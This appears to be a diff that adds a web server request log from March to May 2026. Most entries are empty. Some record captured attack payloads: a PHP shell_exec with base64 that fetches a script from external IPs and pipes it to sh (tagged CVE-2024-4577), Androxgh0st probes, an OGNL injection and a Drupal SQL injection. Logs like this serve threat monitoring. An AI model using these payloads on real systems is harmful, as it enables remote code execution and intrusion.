@@ -1,0 +1,606 @@
+3/17/2026 2:35:54 AM - {}
+3/17/2026 2:35:59 AM - {}
+3/17/2026 2:36:04 AM - {}
+3/17/2026 2:36:09 AM - {}
+3/17/2026 2:36:14 AM - {}
+3/17/2026 2:36:19 AM - {}
+3/17/2026 11:50:00 AM - {"0x%5B%5D":"androxgh0st"}
+3/17/2026 8:08:58 PM - {}
+3/17/2026 10:50:06 PM - {}
+3/17/2026 10:50:11 PM - {}
+3/17/2026 10:50:16 PM - {}
+3/17/2026 10:50:21 PM - {}
+3/17/2026 10:50:26 PM - {}
+3/17/2026 11:06:37 PM - {}
+3/17/2026 11:06:42 PM - {}
+3/17/2026 11:06:47 PM - {}
+3/17/2026 11:06:52 PM - {}
+3/17/2026 11:06:57 PM - {}
+3/17/2026 11:52:01 PM - {}
+3/17/2026 11:52:06 PM - {}
+3/17/2026 11:52:11 PM - {}
+3/17/2026 11:52:16 PM - {}
+3/17/2026 11:52:21 PM - {}
+3/17/2026 11:52:26 PM - {}
+3/18/2026 12:05:50 AM - {}
+3/18/2026 12:05:55 AM - {}
+3/18/2026 12:06:00 AM - {}
+3/18/2026 12:06:05 AM - {}
+3/18/2026 12:06:10 AM - {}
+3/18/2026 12:06:15 AM - {}
+3/18/2026 12:26:58 AM - {}
+3/18/2026 12:27:03 AM - {}
+3/18/2026 12:27:08 AM - {}
+3/18/2026 12:27:13 AM - {}
+3/18/2026 12:27:18 AM - {}
+3/18/2026 12:27:23 AM - {}
+3/18/2026 12:53:51 AM - {}
+3/18/2026 12:53:56 AM - {}
+3/18/2026 12:54:01 AM - {}
+3/18/2026 12:54:06 AM - {}
+3/18/2026 12:54:11 AM - {}
+3/18/2026 12:54:16 AM - {}
+3/18/2026 1:45:21 AM - {}
+3/18/2026 1:45:26 AM - {}
+3/18/2026 1:45:31 AM - {}
+3/18/2026 1:45:36 AM - {}
+3/18/2026 1:45:41 AM - {}
+3/18/2026 1:45:46 AM - {}
+3/18/2026 2:09:19 AM - {}
+3/18/2026 2:18:10 AM - {}
+3/18/2026 2:18:15 AM - {}
+3/18/2026 2:18:20 AM - {}
+3/18/2026 2:18:25 AM - {}
+3/18/2026 2:18:30 AM - {}
+3/18/2026 2:18:35 AM - {}
+3/18/2026 2:31:02 AM - {}
+3/18/2026 2:31:07 AM - {}
+3/18/2026 2:31:22 AM - {}
+3/18/2026 4:25:09 AM - {}
+3/18/2026 4:25:14 AM - {}
+3/18/2026 4:25:19 AM - {}
+3/18/2026 4:25:24 AM - {}
+3/18/2026 4:25:29 AM - {}
+3/18/2026 4:25:34 AM - {}
+3/18/2026 5:07:03 AM - {}
+3/18/2026 5:20:09 AM - {}
+3/18/2026 5:20:14 AM - {}
+3/18/2026 5:20:19 AM - {}
+3/18/2026 5:20:24 AM - {}
+3/18/2026 5:20:29 AM - {}
+3/18/2026 5:20:34 AM - {}
+3/18/2026 5:53:52 AM - {}
+3/18/2026 5:53:57 AM - {}
+3/18/2026 6:04:57 AM - {}
+3/18/2026 6:05:02 AM - {}
+3/18/2026 6:05:07 AM - {}
+3/18/2026 6:05:12 AM - {}
+3/18/2026 6:05:17 AM - {}
+3/18/2026 6:05:22 AM - {}
+3/18/2026 6:05:27 AM - {}
+3/18/2026 6:48:18 AM - {}
+3/18/2026 6:48:23 AM - {}
+3/18/2026 6:48:28 AM - {}
+3/18/2026 6:48:38 AM - {}
+3/18/2026 6:48:43 AM - {}
+3/18/2026 7:16:45 AM - {}
+3/18/2026 7:16:50 AM - {}
+3/18/2026 7:16:55 AM - {}
+3/18/2026 7:17:00 AM - {}
+3/18/2026 7:17:05 AM - {}
+3/18/2026 7:17:10 AM - {}
+3/18/2026 7:20:36 AM - {}
+3/18/2026 7:20:41 AM - {}
+3/18/2026 7:20:46 AM - {}
+3/18/2026 7:20:51 AM - {}
+3/18/2026 7:20:56 AM - {}
+3/18/2026 7:21:01 AM - {}
+3/19/2026 1:30:06 AM - {}
+3/19/2026 4:04:54 AM - {}
+3/19/2026 10:50:04 AM - {}
+3/19/2026 7:05:52 PM - {}
+3/19/2026 9:49:10 PM - {}
+3/20/2026 1:32:57 PM - {}
+3/21/2026 7:00:53 AM - {}
+3/22/2026 2:58:50 PM - {}
+3/22/2026 4:25:11 PM - {}
+3/23/2026 1:09:55 AM - {}
+3/23/2026 2:45:55 AM - {}
+3/23/2026 7:14:52 AM - {}
+3/23/2026 7:15:05 AM - {}
+3/23/2026 6:11:57 PM - {"0x%5B%5D":"androxgh0st"}
+3/24/2026 9:14:29 AM - {}
+3/24/2026 12:47:17 PM - {}
+3/24/2026 1:41:32 PM - {}
+3/24/2026 3:06:58 PM - {}
+3/24/2026 6:39:15 PM - {}
+3/25/2026 4:32:37 AM - {}
+3/25/2026 5:25:01 AM - {}
+3/25/2026 5:44:25 AM - {}
+3/26/2026 12:48:48 AM - {}
+3/26/2026 5:41:37 AM - {}
+3/26/2026 5:05:48 PM - {}
+3/27/2026 5:57:44 AM - {}
+3/28/2026 5:25:26 AM - {}
+3/28/2026 8:21:44 AM - {}
+3/28/2026 9:39:20 AM - {"0x%5B%5D":"androxgh0st"}
+3/28/2026 3:42:25 PM - {"0x%5B%5D":"androxgh0st"}
+3/29/2026 12:27:24 PM - {}
+3/29/2026 1:47:03 PM - {}
+3/29/2026 9:52:40 PM - {}
+3/29/2026 10:18:02 PM - {}
+3/30/2026 3:27:53 AM - {}
+3/30/2026 6:04:38 AM - {}
+3/30/2026 8:50:33 AM - {}
+3/30/2026 10:29:29 AM - {}
+3/30/2026 11:25:53 PM - {"d2":"dJyOpkyJ0hHduwWczR2cvUGZvN2L3gTMvgzNx4CN24SNxEjLzATMv8iOwRHdodCKzRnblRnbvN2X0V2ZfVGbpZGKsFmdlBkIsIiIsIibvlGdj5Wdm9VZ0FWZyNmIsIyYuVnZfJXZzV3XsxWYjJyW"}
+3/31/2026 1:49:55 AM - {}
+3/31/2026 6:42:29 AM - {}
+3/31/2026 2:52:01 PM - {}
+4/1/2026 2:47:43 PM - {}
+4/1/2026 9:03:08 PM - {}
+4/2/2026 9:57:55 AM - {}
+4/2/2026 9:36:15 PM - {}
+4/3/2026 1:25:44 AM - {}
+4/3/2026 6:00:18 AM - {}
+4/3/2026 9:29:37 AM - {}
+4/3/2026 11:16:38 AM - {}
+4/3/2026 3:29:48 PM - {}
+4/3/2026 4:38:56 PM - {}
+4/4/2026 2:06:14 PM - {}
+4/4/2026 2:27:13 PM - {}
+4/4/2026 5:15:26 PM - {}
+4/5/2026 12:55:50 AM - {}
+4/5/2026 6:16:41 PM - {}
+4/5/2026 8:55:19 PM - {}
+4/6/2026 12:09:20 PM - {}
+4/6/2026 6:12:26 PM - {}
+4/7/2026 6:06:30 AM - {}
+4/7/2026 4:56:59 PM - {}
+4/7/2026 4:59:56 PM - {}
+4/8/2026 3:01:02 AM - {}
+4/8/2026 3:09:29 PM - {}
+4/8/2026 6:15:37 PM - {}
+4/8/2026 7:24:46 PM - {}
+4/9/2026 4:01:11 AM - {}
+4/9/2026 2:33:47 PM - {}
+4/9/2026 8:28:54 PM - {}
+4/10/2026 12:05:59 AM - {}
+4/10/2026 2:32:27 AM - {}
+4/10/2026 2:35:05 PM - {}
+4/11/2026 5:00:36 PM - {}
+4/12/2026 10:06:30 AM - {}
+4/13/2026 3:50:35 AM - {}
+4/13/2026 11:02:34 PM - {}
+4/14/2026 12:04:22 AM - {}
+4/14/2026 3:07:24 AM - {"debug":"command","expression":"%23req%3d%23context.get(%27co%27%2b%27m.open%27%2b%27symphony.xwo%27%2b%27rk2.disp%27%2b%27atcher.HttpSer%27%2b%27vletReq%27%2b%27uest%27),%23resp%3d%23context.get(%27co%27%2b%27m.open%27%2b%27symphony.xwo%27%2b%27rk2.disp%27%2b%27atcher.HttpSer%27%2b%27vletRes%27%2b%27ponse%27),%23resp.setCharacterEncoding(%27UTF-8%27),%23resp.getWriter().print(%22web%22),%23resp.getWriter().print(%22path:%22),%23resp.getWriter().print(%23req.getSession().getServletContext().getRealPath(%22/%22)),%23resp.getWriter().flush(),%23resp.getWriter().close()"}
+4/14/2026 12:34:31 PM - {}
+4/15/2026 5:06:26 PM - {}
+4/16/2026 1:46:10 AM - {"pass":"lol","form_build_id":"","form_id":"user_login_block","op":"Log+in","name[0 or updatexml(0x23,concat(1,md5(999999999)),1)%23]":"bob","name[0]":"a"}
+4/16/2026 1:46:52 AM - {}
+4/16/2026 1:48:30 AM - {"<?xml version":"'1.0' encoding='UTF-8'?>"}
+4/16/2026 2:57:49 AM - {}
+4/16/2026 2:59:29 AM - {}
+4/16/2026 9:16:56 AM - {}
+4/16/2026 2:38:14 PM - {"0x%5B%5D":"DTAB"}
+4/17/2026 2:50:41 AM - {}
+4/17/2026 10:30:52 PM - {}
+4/18/2026 1:30:54 AM - {}
+4/18/2026 7:07:19 AM - {}
+4/18/2026 7:07:21 AM - {}
+4/18/2026 7:07:37 AM - {}
+4/18/2026 1:56:24 PM - {}
+4/18/2026 3:57:59 PM - {}
+4/19/2026 8:10:59 AM - {}
+4/19/2026 9:58:37 AM - {}
+4/19/2026 2:02:12 PM - {}
+4/19/2026 2:28:01 PM - {}
+4/20/2026 9:24:26 AM - {}
+4/20/2026 4:20:35 PM - {}
+4/21/2026 5:15:03 AM - {}
+4/21/2026 6:58:28 AM - {}
+4/21/2026 9:43:33 AM - {}
+4/21/2026 8:51:47 PM - {}
+4/22/2026 3:41:24 AM - {"0x%5B%5D":"androxgh0st"}
+4/22/2026 3:45:01 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/22/2026 3:35:14 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/22/2026 5:38:30 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/22/2026 9:31:49 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/23/2026 12:14:39 AM - {}
+4/23/2026 3:51:04 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/25/2026 1:59:52 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/25/2026 6:01:05 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/25/2026 9:22:53 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/25/2026 10:38:15 PM - {"0x%5B%5D":"androxgh0st"}
+4/26/2026 9:08:04 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/26/2026 1:07:41 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/26/2026 1:46:26 PM - {}
+4/26/2026 1:56:25 PM - {}
+4/26/2026 6:51:56 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/27/2026 7:09:45 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/27/2026 10:26:44 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/27/2026 1:41:56 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/28/2026 12:14:03 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/28/2026 1:42:48 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjA0Ljc2LjIwMy4xOTYvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMDQuNzYuMjAzLjE5Ni9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+4/28/2026 7:40:02 PM - {"rand%5EX":"_tools"}
+4/29/2026 1:03:49 AM - {}
+4/29/2026 6:44:37 AM - {}
+4/30/2026 6:14:01 AM - {}
+4/30/2026 12:27:22 PM - {}
+4/30/2026 1:03:16 PM - {"0x%5B%5D":"androxgh0st"}
+5/1/2026 6:37:52 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/1/2026 11:43:34 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/1/2026 12:49:05 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/1/2026 7:25:13 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/2/2026 6:22:01 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/2/2026 11:15:47 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/3/2026 7:21:49 AM - {"0x%5B%5D":"androxgh0st"}
+5/3/2026 12:29:07 PM - {"0x%5B%5D":"androxgh0st"}
+5/3/2026 8:43:16 PM - {"0x%5B%5D":"DTAB"}
+5/4/2026 12:33:14 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/4/2026 8:21:05 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/5/2026 1:42:53 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/5/2026 4:06:47 PM - {"0x%5B%5D":"androxgh0st"}
+5/6/2026 3:45:06 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/6/2026 8:33:03 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/6/2026 11:37:57 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/7/2026 10:34:05 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/8/2026 7:41:04 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/8/2026 6:52:39 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/9/2026 4:43:27 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/9/2026 1:54:36 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/9/2026 8:00:08 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/10/2026 2:14:56 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/10/2026 11:43:39 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/11/2026 12:01:53 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/11/2026 1:16:08 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+5/11/2026 9:43:57 PM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMTI1LjEzNS4xNjkuMTcxL3NoKSB8IHNoIC1zIGN2ZV8yMDI0XzQ1Nzcuc2VsZnJlcA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
